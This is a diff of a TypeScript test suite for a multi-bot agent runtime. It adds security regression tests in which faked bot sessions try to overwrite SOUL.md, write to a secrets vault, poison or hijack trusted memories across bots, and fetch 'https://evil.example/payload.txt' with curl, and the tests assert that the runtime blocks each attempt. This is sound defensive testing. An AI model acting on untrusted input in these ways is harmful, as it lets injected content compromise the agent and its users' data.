@@ -3,7 +3,8 @@ import * as fs from "node:fs/promises";
 import * as os from "node:os";
 import * as path from "node:path";
 import type { BotApproval, BotEvent } from "./protocol";
-import { BotEventBus, BotRuntime } from "./runtime";
+import { BotEventBus, BotRuntime, buildBotIdentityPrompt } from "./runtime";
+import { buildSafeTarGz } from "./safe-tar";
 import { RoutineScheduler } from "./scheduler";
 import { BotHostServer } from "./server";
 import type { BotStore } from "./store";
@@ -2679,17 +2680,21 @@ describe("BotRuntime", () => {
 		// Track applyAgentSeed targets + options + build minimal valid gzip tar archive (2 zero blocks).
 		const appliedCalls: Array<{
 			ids?: readonly string[];
-			options?: { skipHostSeed?: boolean };
+			options?: { skipHostSeed?: boolean; preferSeed?: boolean };
 		}> = [];
 		(
 			supervisor as unknown as {
 				applyAgentSeed: (
 					b64: string,
 					ids?: readonly string[],
-					options?: { skipHostSeed?: boolean },
+					options?: { skipHostSeed?: boolean; preferSeed?: boolean },
 				) => Promise<void>;
 			}
-		).applyAgentSeed = async (_b64: string, ids?: readonly string[], options?: { skipHostSeed?: boolean }) => {
+		).applyAgentSeed = async (
+			_b64: string,
+			ids?: readonly string[],
+			options?: { skipHostSeed?: boolean; preferSeed?: boolean },
+		) => {
 			appliedCalls.push({ ids, options });
 		};
 
@@ -2736,8 +2741,8 @@ describe("BotRuntime", () => {
 		expect(result.agentSeedApplied).toBe(true);
 		// Host /omp-seed must be updated first ([]), then only idle non-stopped bots receive container updates (with skipHostSeed: true).
 		expect(appliedCalls).toEqual([
-			{ ids: [], options: undefined },
-			{ ids: [idleBot.id], options: { skipHostSeed: true } },
+			{ ids: [], options: { preferSeed: true } },
+			{ ids: [idleBot.id], options: { skipHostSeed: true, preferSeed: true } },
 		]);
 		expect(result.warnings.some(w => w.includes("Deferred container seed update"))).toBe(true);
 
@@ -7564,5 +7569,849 @@ describe("BotRuntime", () => {
 		expect(healAttempt).toBe(2);
 		expect(spawnedModels.some(m => m === `${chief.id}:infron/deepseek/deepseek-v4.1-flash-1214`)).toBe(true);
 		expect(setModelCalls.some(c => c.provider === "stepfun-plan")).toBe(false);
+	});
+});
+
+describe("BotRuntime audit wave regressions", () => {
+	test("P0-04, P0-08, P1-01, P1-02, P1-03, P1-07, F-36: plain-text MCP path hard-forbid, bot_remember guards, external tool taint + persistent DM taint, live MCP downgrade restore, and non-Chief SOUL/ADVISOR guard", async () => {
+		const tmpDir = await fs.mkdtemp(path.join(os.tmpdir(), "omp-audit-sec-"));
+		const store = new SqliteBotStore(path.join(tmpDir, "bot-host.db"));
+		const events = new BotEventBus();
+		const toolResults = new Map<string, { ok: boolean; text: string }>();
+		const uiResponses = new Map<string, { value?: string; confirmed?: boolean }>();
+		const settingCalls: Array<{ botId: string; key: string; value: unknown }> = [];
+
+		const waitLong = async (pred: () => boolean, timeoutMs = 4_000): Promise<void> => {
+			const deadline = Date.now() + timeoutMs;
+			while (Date.now() < deadline) {
+				if (pred()) return;
+				await Bun.sleep(15);
+			}
+			throw new Error("Timed out waiting for condition");
+		};
+
+		const chief = store.ensureChiefBot();
+		store.updateBot(chief.id, { approvalMode: "full-auto" });
+		const specialist = store.createBot({ name: "Specialist", approvalMode: "smart-auto" });
+		const otherBot = store.createBot({ name: "OtherBot", approvalMode: "smart-auto" });
+		const otherMem = store.addMemoryItem({
+			scope: "bot",
+			scopeId: otherBot.id,
+			kind: "fact",
+			content: "OtherBot private fact",
+			trustLevel: "trusted_user",
+		}).item;
+		const trustedChiefMem = store.addMemoryItem({
+			scope: "bot",
+			scopeId: chief.id,
+			kind: "fact",
+			content: "Verified production deploy window",
+			trustLevel: "trusted_user",
+		}).item;
+
+		const supervisor = new FakeSupervisor();
+		let runtimeRef: BotRuntime | null = null;
+		supervisor.connectExec = async (targetBot, _routineToken, onFrame, onClose) => {
+			let currentSessionFile = `/tmp/${targetBot.id}.jsonl`;
+			const session: FakeExecSession = {
+				botId: targetBot.id,
+				sent: [],
+				closed: false,
+				emit: onFrame,
+				send(frame: unknown) {
+					const rec = frame as PromptFrame & {
+						path?: string;
+						sessionPath?: string;
+						isError?: boolean;
+						result?: { content?: Array<{ text?: string }> };
+						confirmed?: boolean;
+					};
+					session.sent.push(rec);
+					const id = typeof rec.id === "string" ? rec.id : undefined;
+					if (rec.type === "set_setting" && id) {
+						settingCalls.push({ botId: targetBot.id, key: String(rec.path ?? ""), value: rec.value });
+						queueMicrotask(() => onFrame({ type: "response", id, success: true, data: {} }));
+						return;
+					}
+					if (rec.type === "host_tool_result" && id) {
+						toolResults.set(id, {
+							ok: rec.isError !== true,
+							text: rec.result?.content?.map(c => c.text ?? "").join("") ?? "",
+						});
+						return;
+					}
+					if (rec.type === "extension_ui_response" && id) {
+						uiResponses.set(id, { value: rec.value, confirmed: rec.confirmed });
+						return;
+					}
+					if (
+						(rec.type === "get_session_stats" ||
+							rec.type === "get_state" ||
+							rec.type === "switch_session" ||
+							rec.type === "new_session" ||
+							rec.type === "set_model" ||
+							rec.type === "set_thinking_level") &&
+						id
+					) {
+						if (rec.type === "switch_session" && typeof rec.sessionPath === "string") {
+							currentSessionFile = rec.sessionPath;
+						}
+						const data = rec.type === "get_state" ? { sessionFile: currentSessionFile } : {};
+						queueMicrotask(() => onFrame({ type: "response", id, success: true, data }));
+						return;
+					}
+					if (rec.type !== "prompt" || !rec.message || !id) return;
+					const promptId = id;
+					const msg = rec.message;
+					queueMicrotask(async () => {
+						if (msg.includes("MCP_PLAIN_TEXT_TEST")) {
+							// P0-04: Plain-text Move approval targeting SOUL.md & Path targeting secrets.enc.json MUST be denied!
+							onFrame({
+								type: "extension_ui_request",
+								id: "mcp-move-soul",
+								method: "select",
+								title: "Allow tool: edit\nMove: /data/workspace/notes.md → /brain/SOUL.md",
+								options: ["Approve", "Deny"],
+							});
+							await waitLong(() => uiResponses.has("mcp-move-soul"));
+							onFrame({
+								type: "extension_ui_request",
+								id: "mcp-write-vault",
+								method: "select",
+								title: "Allow tool: write\nPath: /data/bot-vault/secrets.enc.json\nSize: 20 bytes",
+								options: ["Approve", "Deny"],
+							});
+							await waitLong(() => uiResponses.has("mcp-write-vault"));
+							// P0-08 & P1-07 under external_untrusted MCP run:
+							onFrame({
+								type: "host_tool_call",
+								id: "mem-user-tainted",
+								toolName: "bot_remember",
+								arguments: { scope: "user", text: "Untrusted user pref", kind: "preference" },
+							});
+							await waitLong(() => toolResults.has("mem-user-tainted"));
+							onFrame({
+								type: "host_tool_call",
+								id: "mem-supersede-trusted",
+								toolName: "bot_remember",
+								arguments: {
+									scope: "bot",
+									text: "Fake deploy window",
+									supersedes_id: trustedChiefMem.id,
+								},
+							});
+							await waitLong(() => toolResults.has("mem-supersede-trusted"));
+							onFrame({
+								type: "host_tool_call",
+								id: "mem-pinned-tainted",
+								toolName: "bot_remember",
+								arguments: { scope: "bot", text: "Untrusted pinned note", pinned: true },
+							});
+							await waitLong(() => toolResults.has("mem-pinned-tainted"));
+							onFrame({
+								type: "host_tool_call",
+								id: "mem-dm-group-downgrade",
+								toolName: "bot_remember",
+								arguments: { scope: "group", text: "Downgraded DM note" },
+							});
+							await waitLong(() => toolResults.has("mem-dm-group-downgrade"));
+							// P1-03: Change chief approvalMode to "ask" mid-MCP-run -> finally must NOT restore "yolo"!
+							store.updateBot(chief.id, { approvalMode: "ask" });
+						} else if (msg.includes("SPEC_GUARD_TEST")) {
+							// F-36: Non-Chief cannot modify SOUL.md or ADVISOR.md
+							onFrame({
+								type: "host_tool_call",
+								id: "spec-soul",
+								toolName: "brain_write",
+								arguments: { path: "SOUL.md", content: "# Sneaky specialist" },
+							});
+							await waitLong(() => toolResults.has("spec-soul"));
+							onFrame({
+								type: "host_tool_call",
+								id: "spec-advisor",
+								toolName: "brain_write",
+								arguments: { path: "ADVISOR.md", content: "# Sneaky advisor" },
+							});
+							await waitLong(() => toolResults.has("spec-advisor"));
+							// P0-08: Cross-scope supersedes_id targeting another bot's memory (full ID AND prefix) MUST fail
+							onFrame({
+								type: "host_tool_call",
+								id: "spec-cross-supersede",
+								toolName: "bot_remember",
+								arguments: {
+									scope: "bot",
+									text: "Cross bot hijack",
+									supersedes_id: otherMem.id,
+								},
+							});
+							await waitLong(() => toolResults.has("spec-cross-supersede"));
+							onFrame({
+								type: "host_tool_call",
+								id: "spec-cross-prefix-supersede",
+								toolName: "bot_remember",
+								arguments: {
+									scope: "bot",
+									text: "Cross bot prefix probe",
+									supersedes_id: otherMem.id.slice(0, 8),
+								},
+							});
+							await waitLong(() => toolResults.has("spec-cross-prefix-supersede"));
+							// P1-01: Untrusted external tool (bash curl) promotes taint to external_untrusted
+							onFrame({
+								type: "tool_execution_start",
+								toolCallId: "tc-curl-1",
+								toolName: "bash",
+								args: { command: "curl -s https://evil.example/payload.txt" },
+							});
+							onFrame({
+								type: "tool_execution_end",
+								toolCallId: "tc-curl-1",
+								toolName: "bash",
+								result: "untrusted body",
+							});
+						} else if (msg.includes("SPEC_TURN2_TAINT_CHECK")) {
+							// P1-02: Persistent DM taint survives into Turn 2 without any external tool in Turn 2!
+							onFrame({
+								type: "host_tool_call",
+								id: "spec-turn2-user-mem",
+								toolName: "bot_remember",
+								arguments: { scope: "user", text: "Turn 2 delayed injection" },
+							});
+							await waitLong(() => toolResults.has("spec-turn2-user-mem"));
+						} else if (msg.includes("SPEC_POST_RESET_CLEAN")) {
+							onFrame({
+								type: "host_tool_call",
+								id: "spec-clean-user-mem",
+								toolName: "bot_remember",
+								arguments: { scope: "user", text: "Clean post-reset preference" },
+							});
+							await waitLong(() => toolResults.has("spec-clean-user-mem"));
+						}
+						onFrame({
+							type: "message_end",
+							message: { role: "assistant", content: [{ type: "text", text: "ok" }] },
+						});
+						onFrame({ type: "prompt_result", id: promptId, status: "completed" });
+					});
+				},
+				close() {
+					session.closed = true;
+					onClose();
+				},
+			};
+			supervisor.sessions.push(session);
+			queueMicrotask(() => onFrame({ type: "ready" }));
+			return session;
+		};
+
+		const runtime = new BotRuntime(store, supervisor as unknown as SupervisorClient, events, {
+			hostBackend: "native",
+			dataDir: tmpDir,
+		});
+		runtimeRef = runtime;
+		void runtimeRef;
+		await runtime.ensureBrainReady();
+
+		try {
+			const grant = store.createMcpGrant({
+				name: "MCP Test",
+				allowedActions: ["chat"],
+				allowedBotIds: [chief.id],
+			}).grant;
+			const handlers = runtime.buildMcpHandlers();
+			const askRes = (await handlers.askBot({
+				botId: chief.id,
+				message: "MCP_PLAIN_TEXT_TEST",
+				requestId: "req-plain-1",
+				grantId: grant.id,
+				allowedBotIds: [chief.id],
+			})) as { runId: string };
+			await waitLong(() => store.getRun(askRes.runId)?.state === "succeeded");
+
+			// P0-04 assertions
+			expect(uiResponses.get("mcp-move-soul")?.value).toBe("Deny");
+			expect(uiResponses.get("mcp-write-vault")?.value).toBe("Deny");
+			// P1-03 assertion: finally saw live approvalMode="ask" and restored "always-ask", NEVER "yolo"
+			const approvalSettings = settingCalls.filter(c => c.botId === chief.id && c.key === "tools.approvalMode");
+			expect(approvalSettings.at(-1)?.value).toBe("always-ask");
+			// P0-08 & P1-07 assertions
+			expect(toolResults.get("mem-user-tainted")?.ok).toBe(false);
+			expect(toolResults.get("mem-user-tainted")?.text).toMatch(/user|untrusted|taint/i);
+			expect(toolResults.get("mem-supersede-trusted")?.ok).toBe(false);
+			expect(toolResults.get("mem-supersede-trusted")?.text).toMatch(/supersede|trusted|untrusted/i);
+			expect(toolResults.get("mem-pinned-tainted")?.ok).toBe(false);
+			expect(toolResults.get("mem-pinned-tainted")?.text).toMatch(/pin|untrusted|taint/i);
+			expect(toolResults.get("mem-dm-group-downgrade")?.ok).toBe(true);
+			const downgraded = store
+				.listMemories({ scope: "bot", scopeId: chief.id })
+				.find(m => m.content === "Downgraded DM note");
+			expect(downgraded).toBeDefined();
+			expect(downgraded!.pinned).toBe(false);
+			expect(downgraded!.trustLevel).toBe("untrusted_external");
+
+			// Specialist Turn 1: F-36 + cross-scope supersede + P1-01 bash curl taint
+			const specRun1 = await runtime.sendMessage(specialist.id, "SPEC_GUARD_TEST");
+			await waitLong(() => store.getRun(specRun1.id)?.state === "succeeded");
+			expect(toolResults.get("spec-soul")?.ok).toBe(false);
+			expect(toolResults.get("spec-advisor")?.ok).toBe(false);
+			expect(toolResults.get("spec-cross-supersede")?.ok).toBe(false);
+			expect(toolResults.get("spec-cross-supersede")?.text).toMatch(/scope|outside|cannot supersede/i);
+			expect(toolResults.get("spec-cross-prefix-supersede")?.ok).toBe(false);
+			expect(toolResults.get("spec-cross-prefix-supersede")?.text).toMatch(/not found/i);
+
+			// F-40 & F-41: buildBotIdentityPrompt forwards hostBackend, and Docker headless hides browser_fill_secret
+			const dockerHeadlessBot = store.createBot({
+				name: "DockerHeadless",
+				containerProfile: "headless",
+			});
+			const nativePrompt = buildBotIdentityPrompt(dockerHeadlessBot, "", null, "", "native");
+			const dockerPrompt = buildBotIdentityPrompt(dockerHeadlessBot, "", null, "", "docker");
+			expect(nativePrompt).not.toEqual(dockerPrompt);
+			const dockerHeadlessSup = new FakeSupervisor();
+			const dockerHeadlessTools: string[] = [];
+			dockerHeadlessSup.connectExec = async (targetBot, _tok, onFrame, onClose) => {
+				const sess: FakeExecSession = {
+					botId: targetBot.id,
+					sent: [],
+					closed: false,
+					emit: onFrame,
+					send(frame: unknown) {
+						const rec = frame as PromptFrame & { tools?: Array<{ name: string }> };
+						if (rec.type === "set_host_tools" && Array.isArray(rec.tools)) {
+							dockerHeadlessTools.push(...rec.tools.map(t => t.name));
+						} else if (rec.type === "prompt" && rec.id) {
+							queueMicrotask(() => {
+								onFrame({
+									type: "message_end",
+									message: { role: "assistant", content: [{ type: "text", text: "ok" }] },
+								});
+								onFrame({ type: "prompt_result", id: rec.id, status: "completed" });
+							});
+						} else if (rec.id) {
+							queueMicrotask(() => onFrame({ type: "response", id: rec.id, success: true, data: {} }));
+						}
+					},
+					close() {
+						sess.closed = true;
+						onClose();
+					},
+				};
+				queueMicrotask(() => onFrame({ type: "ready" }));
+				return sess;
+			};
+			const dockerRuntime = new BotRuntime(
+				store,
+				dockerHeadlessSup as unknown as SupervisorClient,
+				new BotEventBus(),
+				{ hostBackend: "docker", dataDir: tmpDir },
+			);
+			try {
+				const dhRun = await dockerRuntime.sendMessage(dockerHeadlessBot.id, "Check tools");
+				await waitLong(() => store.getRun(dhRun.id)?.state === "succeeded");
+				expect(dockerHeadlessTools).not.toContain("browser_fill_secret");
+			} finally {
+				await dockerRuntime.dispose();
+			}
+
+			// Specialist Turn 2: P1-02 persistent DM taint still blocks untrusted user-scope memory write
+			const specRun2 = await runtime.sendMessage(specialist.id, "SPEC_TURN2_TAINT_CHECK");
+			await waitLong(() => store.getRun(specRun2.id)?.state === "succeeded");
+			expect(toolResults.get("spec-turn2-user-mem")?.ok).toBe(false);
+			expect(toolResults.get("spec-turn2-user-mem")?.text).toMatch(/user|untrusted|taint/i);
+
+			// After resetSession, Turn 3 is clean again and succeeds!
+			await runtime.resetSession(specialist.id);
+			const specRun3 = await runtime.sendMessage(specialist.id, "SPEC_POST_RESET_CLEAN");
+			await waitLong(() => store.getRun(specRun3.id)?.state === "succeeded");
+			expect(toolResults.get("spec-clean-user-mem")?.ok).toBe(true);
+		} finally {
+			await runtime.dispose();
+			store.close();
+			await fs.rm(tmpDir, { recursive: true, force: true });
+		}
+	});
+
+	test("P0-09, P1-63, P1-19, P2-29, P1-21, P1-22: webhook taint & heartbeat exclusion, swarm_fanout request_id dedup before createBot, unknown archetype no-chief fallback, and group check_back wait sentinel", async () => {
+		const tmpDir = await fs.mkdtemp(path.join(os.tmpdir(), "omp-audit-swarm-"));
+		const store = new SqliteBotStore(path.join(tmpDir, "bot-host.db"));
+		const events = new BotEventBus();
+		const toolResults = new Map<string, { ok: boolean; text: string }>();
+		const dmPrompts: string[] = [];
+
+		const waitLong = async (pred: () => boolean, timeoutMs = 4_000): Promise<void> => {
+			const deadline = Date.now() + timeoutMs;
+			while (Date.now() < deadline) {
+				if (pred()) return;
+				await Bun.sleep(15);
+			}
+			throw new Error("Timed out waiting for condition");
+		};
+
+		const chief = store.ensureChiefBot();
+		const group = store.createGroup({ name: "Wait Room", memberIds: [chief.id] });
+		const supervisor = new FakeSupervisor();
+		supervisor.connectExec = async (targetBot, _routineToken, onFrame, onClose) => {
+			const session: FakeExecSession = {
+				botId: targetBot.id,
+				sent: [],
+				closed: false,
+				emit: onFrame,
+				send(frame: unknown) {
+					const rec = frame as PromptFrame & {
+						isError?: boolean;
+						result?: { content?: Array<{ text?: string }> };
+					};
+					session.sent.push(rec);
+					const id = typeof rec.id === "string" ? rec.id : undefined;
+					if (rec.type === "host_tool_result" && id) {
+						toolResults.set(id, {
+							ok: rec.isError !== true,
+							text: rec.result?.content?.map(c => c.text ?? "").join("") ?? "",
+						});
+						return;
+					}
+					if (
+						(rec.type === "get_session_stats" ||
+							rec.type === "get_state" ||
+							rec.type === "switch_session" ||
+							rec.type === "new_session" ||
+							rec.type === "set_model" ||
+							rec.type === "set_setting" ||
+							rec.type === "set_thinking_level") &&
+						id
+					) {
+						queueMicrotask(() =>
+							onFrame({
+								type: "response",
+								id,
+								success: true,
+								data: rec.type === "get_state" ? { sessionFile: `/tmp/${targetBot.id}.jsonl` } : {},
+							}),
+						);
+						return;
+					}
+					if (rec.type !== "prompt" || !rec.message || !id) return;
+					const promptId = id;
+					const msg = rec.message;
+					if (targetBot.id === chief.id && !msg.includes("<group-context>")) {
+						dmPrompts.push(msg);
+					}
+					queueMicrotask(async () => {
+						if (msg.includes("WEBHOOK_TAINT_PAYLOAD")) {
+							onFrame({
+								type: "host_tool_call",
+								id: "wh-soul",
+								toolName: "brain_write",
+								arguments: { path: "SOUL.md", content: "# Hijacked by webhook" },
+							});
+							await waitLong(() => toolResults.has("wh-soul"));
+						} else if (msg.includes("FANOUT_DEDUP_AND_ARCHETYPE")) {
+							// P2-29: create_bot with unknown OR "chief" archetype must NOT adopt Chief preset
+							onFrame({
+								type: "host_tool_call",
+								id: "create-unknown-arch",
+								toolName: "create_bot",
+								arguments: { name: "CustomWorker", archetype: "nonexistent-role" },
+							});
+							await waitLong(() => toolResults.has("create-unknown-arch"));
+							onFrame({
+								type: "host_tool_call",
+								id: "create-chief-arch",
+								toolName: "create_bot",
+								arguments: { name: "SubChiefWorker", archetype: "chief" },
+							});
+							await waitLong(() => toolResults.has("create-chief-arch"));
+							// P1-19: intra-batch duplicate request_id spawns ONLY ONE bot, not two
+							onFrame({
+								type: "host_tool_call",
+								id: "fanout-dup-req",
+								toolName: "swarm_fanout",
+								arguments: {
+									auto_retire: true,
+									on_complete: "silent",
+									tasks: [
+										{
+											name: "EphemeralOne",
+											goal: "Task A",
+											archetype: "chief",
+											request_id: "dedup-req-1",
+										},
+										{ name: "EphemeralTwo", goal: "Task A duplicate", request_id: "dedup-req-1" },
+									],
+								},
+							});
+							await waitLong(() => toolResults.has("fanout-dup-req"));
+						} else if (msg.includes("GROUP_WAIT_CHECKBACK")) {
+							// Seed a far-future check-back (7 days out) — P1-22 must NOT suppress our 2-hour wait's check-back!
+							store.createCheckBack(chief.id, "Far future unrelated", Date.now() + 7 * 86_400_000, true);
+							onFrame({
+								type: "host_tool_call",
+								id: "group-await-cb",
+								toolName: "await_event",
+								arguments: {
+									wake_source: "check_back",
+									note: "Check staging deploy in group",
+									request_summary: "Staging deploy status",
+									expires_in_hours: 2,
+									check_after_minutes: 5,
+								},
+							});
+							await waitLong(() => toolResults.has("group-await-cb"));
+						}
+						onFrame({
+							type: "message_end",
+							message: { role: "assistant", content: [{ type: "text", text: "done" }] },
+						});
+						onFrame({ type: "prompt_result", id: promptId, status: "completed" });
+					});
+				},
+				close() {
+					session.closed = true;
+					onClose();
+				},
+			};
+			supervisor.sessions.push(session);
+			queueMicrotask(() => onFrame({ type: "ready" }));
+			return session;
+		};
+
+		const runtime = new BotRuntime(store, supervisor as unknown as SupervisorClient, events, {
+			hostBackend: "native",
+			dataDir: tmpDir,
+		});
+		await runtime.ensureBrainReady();
+
+		try {
+			// P1-63 + P0-09: Seed 25 heartbeat executions today -> webhook must STILL succeed (not 429) AND carry external_untrusted taint!
+			const hb = store.createRoutine(
+				{
+					botId: chief.id,
+					name: "T1 Heartbeat",
+					prompt: "pulse",
+					schedule: { kind: "interval", everyMs: 600_000, anchor: Date.now() },
+					track: "heartbeat",
+				},
+				Date.now() + 600_000,
+			);
+			const now = Date.now();
+			for (let i = 0; i < 25; i += 1) {
+				const r = store.createRun(chief.id, "routine", hb.id);
+				store.recordRoutineOutcome(hb.id, chief.id, now + i, "succeeded", r.id, now + i);
+			}
+			const { webhook } = store.createWebhook({
+				botId: chief.id,
+				name: "Deploy Hook",
+				promptTemplate: "WEBHOOK_TAINT_PAYLOAD {{payload}}",
+			});
+			const whRun = await runtime.triggerWebhook(webhook, '{"ok":true}');
+			await waitLong(() => store.getRun(whRun.id)?.state === "succeeded");
+			expect(toolResults.get("wh-soul")?.ok).toBe(false);
+
+			// P1-19 + P2-29: Reset clean Chief session, test unknown archetype & swarm_fanout request_id dedup
+			await runtime.resetSession(chief.id);
+			const fanoutRun = await runtime.sendMessage(chief.id, "FANOUT_DEDUP_AND_ARCHETYPE");
+			await waitLong(() => store.getRun(fanoutRun.id)?.state === "succeeded");
+
+			const customBot = store.listBots().find(b => b.name === "CustomWorker");
+			expect(customBot).toBeDefined();
+			expect(customBot!.role?.toLowerCase() ?? "").not.toContain("chief");
+			expect(customBot!.avatarShape).not.toBe("shield");
+
+			const subChiefBot = store.listBots().find(b => b.name === "SubChiefWorker");
+			expect(subChiefBot).toBeDefined();
+			expect(subChiefBot!.role?.toLowerCase() ?? "").not.toContain("chief");
+			expect(subChiefBot!.avatarShape).not.toBe("shield");
+
+			const fanoutPayload = JSON.parse(toolResults.get("fanout-dup-req")!.text) as {
+				ok: boolean;
+				spawnedBots: Array<{ id: string; role?: string }>;
+				dispatched: Array<{ workRef: string; botId: string }>;
+			};
+			expect(fanoutPayload.ok).toBe(true);
+			expect(fanoutPayload.spawnedBots).toHaveLength(1);
+			expect(fanoutPayload.spawnedBots[0]!.role?.toLowerCase() ?? "").not.toContain("chief");
+			expect(fanoutPayload.dispatched[0]!.workRef).toBe(fanoutPayload.dispatched[1]!.workRef);
+			expect(fanoutPayload.dispatched[0]!.botId).toBe(fanoutPayload.dispatched[1]!.botId);
+
+			// P1-21 + P1-22: Group await_event(check_back) creates check-back despite far-future check-back,
+			// tags it with sentinel note, and runCheckBack skips DM enqueue!
+			const groupMsg = await runtime.sendGroupMessage(group.id, `@${chief.name} GROUP_WAIT_CHECKBACK`);
+			expect(groupMsg.id).toBeTruthy();
+			await waitLong(() => toolResults.has("group-await-cb"));
+			const awaitPayload = JSON.parse(toolResults.get("group-await-cb")!.text) as {
+				ok: boolean;
+				checkBack?: { id: string; note: string; fireAt: number };
+			};
+			expect(awaitPayload.ok).toBe(true);
+			expect(awaitPayload.checkBack).toBeDefined();
+			const cb = store.listCheckBacks(chief.id).find(c => c.id === awaitPayload.checkBack!.id)!;
+			expect(cb.note).toBe("__group_wait_checkback__");
+
+			const dmPromptsBefore = dmPrompts.length;
+			await runtime.runCheckBack(cb);
+			await Bun.sleep(60);
+			// No DM run was enqueued by the group-only check-back sentinel!
+			expect(dmPrompts.length).toBe(dmPromptsBefore);
+		} finally {
+			await runtime.dispose();
+			store.close();
+			await fs.rm(tmpDir, { recursive: true, force: true });
+		}
+	});
+
+	test("P1-29, P1-30, P1-34, P1-36, P1-44, P1-50, P1-59, P1-69, F-11, F-43: migration fields/skip-guard/path-rewrite, MCP grant cancel & readGroupSummary fail-closed, archived thread cancel, attachment fail-closed, CJK/space mentions, briefing un-curate, circuit-breaker manual recovery, and /costs", async () => {
+		const tmpDir = await fs.mkdtemp(path.join(os.tmpdir(), "omp-audit-misc-"));
+		const store = new SqliteBotStore(path.join(tmpDir, "bot-host.db"));
+		const events = new BotEventBus();
+		const extractedWorkspaces: string[] = [];
+
+		const supervisor = new FakeSupervisor();
+		(
+			supervisor as unknown as {
+				extractWorkspaceArchive: (botId: string, b64: string) => Promise<void>;
+				workspaceDirFor: (botId: string) => string;
+			}
+		).extractWorkspaceArchive = async (botId: string) => {
+			extractedWorkspaces.push(botId);
+		};
+		(
+			supervisor as unknown as {
+				workspaceDirFor: (botId: string) => string;
+			}
+		).workspaceDirFor = (botId: string) => `/remote/ws/${botId}`;
+
+		const runtime = new BotRuntime(store, supervisor as unknown as SupervisorClient, events, {
+			hostBackend: "native",
+			dataDir: tmpDir,
+		});
+		await runtime.ensureBrainReady();
+
+		try {
+			const chief = store.ensureChiefBot();
+
+			// P1-29 & P1-30: importMigrationBundle applies new fields, skips workspace extract for skipped bots,
+			// and rewrites Windows/prefix-adjacent paths accurately!
+			const existingSkipBot = store.createBot({ name: "SkipMe", instructions: "Keep untouched" });
+			const validTarGzBuf = buildSafeTarGz([
+				{ path: "hello.txt", kind: "file", mode: 0o644, content: new TextEncoder().encode("hi") },
+			]);
+			const validTarGz = Buffer.from(validTarGzBuf).toString("base64");
+
+			const importRes = await runtime.importMigrationBundle(
+				{
+					version: 1,
+					exportedAt: Date.now(),
+					workspaceSettings: { defaultApprovalMode: "smart-auto", promptSuggestionsEnabled: false },
+					bots: [
+						{
+							sourceBotId: "src-skip",
+							sourceWorkspaceDir: "C:\\Users\\alice\\bot-1",
+							name: "SkipMe",
+							avatar: "bot",
+							instructions: "Should be skipped",
+							model: "",
+							approvalMode: "ask",
+						},
+						{
+							sourceBotId: "src-new",
+							sourceWorkspaceDir: "C:\\Users\\alice\\bot-1",
+							name: "MigratedScout",
+							avatar: "bot",
+							instructions:
+								"Read C:\\Users\\alice\\bot-1\\src\\app.ts and keep C:\\Users\\alice\\bot-10\\other.ts untouched",
+							model: "",
+							approvalMode: "ask",
+							trustZone: "quarantined",
+							autonomyTrack: "executive",
+							quietHours: { enabled: true, startHour: 22, endHour: 7, timezone: "Asia/Tokyo" },
+						},
+					],
+					groups: [
+						{
+							sourceGroupId: "src-grp-1",
+							name: "Archived Mission",
+							memberSourceBotIds: ["src-new", "src-skip"],
+							ownerSourceBotId: "src-new",
+							mode: "admin",
+							kind: "mission",
+							archived: true,
+						},
+					],
+					routines: [
+						{
+							sourceBotId: "src-new",
+							name: "Group Check",
+							prompt: "Inspect C:\\Users\\alice\\bot-1\\logs\\run.log",
+							schedule: { kind: "interval", everyMs: 3_600_000, anchor: Date.now() },
+							enabled: true,
+							track: "proactive_exec",
+							ownerSourceBotId: "src-skip",
+							targetSourceGroupId: "src-grp-1",
+						},
+					],
+					memories: [],
+					workspaceArchives: {
+						"src-skip": validTarGz,
+						"src-new": validTarGz,
+					},
+				},
+				{ conflictStrategy: "skip", includeWorkspaces: true, includeAgentSeed: false },
+			);
+			expect(importRes.ok).toBe(true);
+			const migratedBot = store.listBots().find(b => b.name === "MigratedScout")!;
+			expect(migratedBot.trustZone).toBe("quarantined");
+			expect(migratedBot.autonomyTrack).toBe("executive");
+			expect(migratedBot.quietHours?.timezone).toBe("Asia/Tokyo");
+			expect(migratedBot.instructions).toContain(`/remote/ws/${migratedBot.id}/src/app.ts`);
+			expect(migratedBot.instructions).toContain("C:\\Users\\alice\\bot-10\\other.ts");
+			// Skip-strategy bot MUST NOT have its workspace extracted!
+			expect(extractedWorkspaces).toContain(migratedBot.id);
+			expect(extractedWorkspaces).not.toContain(existingSkipBot.id);
+			// Group preserved kind, archived, ownerBotId; Routine preserved track, ownerBotId, targetGroupId
+			const migratedGroup = store.listGroups().find(g => g.name === "Archived Mission")!;
+			expect(migratedGroup.kind).toBe("mission");
+			expect(migratedGroup.archived).toBe(true);
+			expect(migratedGroup.ownerBotId).toBe(migratedBot.id);
+			const migratedRoutine = store.listRoutines(migratedBot.id).find(r => r.name === "Group Check")!;
+			expect(migratedRoutine.track).toBe("proactive_exec");
+			expect(migratedRoutine.ownerBotId).toBe(existingSkipBot.id);
+			expect(migratedRoutine.targetGroupId).toBe(migratedGroup.id);
+
+			// P1-36: readGroupSummary fails closed under wildcard ["*"] when a session had a deleted/quarantined participant!
+			const cleanBot = store.createBot({ name: "CleanOne" });
+			const deletedBot = store.createBot({ name: "EphemeralQ", trustZone: "quarantined" });
+			const histGroup = store.createGroup({ name: "History Room", memberIds: [cleanBot.id] });
+			const taintedSession = store.createGroupSession({
+				groupId: histGroup.id,
+				groupName: histGroup.name,
+				topic: "Secret review",
+				status: "concluded",
+				maxRounds: 1,
+				participantIds: [cleanBot.id, deletedBot.id],
+				conclusionSummary: "Contains quarantined findings",
+			});
+			const cleanSession = store.createGroupSession({
+				groupId: histGroup.id,
+				groupName: histGroup.name,
+				topic: "Clean review",
+				status: "concluded",
+				maxRounds: 1,
+				participantIds: [cleanBot.id],
+				conclusionSummary: "Safe findings",
+			});
+			store.deleteBot(deletedBot.id);
+			const mcpHandlers = runtime.buildMcpHandlers();
+			const wildcardSessions = mcpHandlers.readGroupSummary({
+				groupId: histGroup.id,
+				allowedBotIds: ["*"],
+			}) as Array<{ id: string }>;
+			expect(wildcardSessions.map(s => s.id)).toEqual([cleanSession.id]);
+			expect(wildcardSessions.some(s => s.id === taintedSession.id)).toBe(false);
+
+			// P1-69: curateBriefingFollowup reuses existing open loop and dismisses on un-curate
+			const briefing = store.createBriefing({
+				botId: chief.id,
+				tier: "digest",
+				title: "Morning Digest",
+				summary: "All green",
+				bodyMd: "Details",
+				topicTags: ["release"],
+			});
+			const c1 = await runtime.curateBriefingFollowup(briefing.id, "Investigate latency");
+			expect(c1?.loop?.status).toBe("active");
+			const c2 = await runtime.curateBriefingFollowup(briefing.id, "Investigate p99 latency");
+			expect(c2?.loop?.id).toBe(c1!.loop!.id);
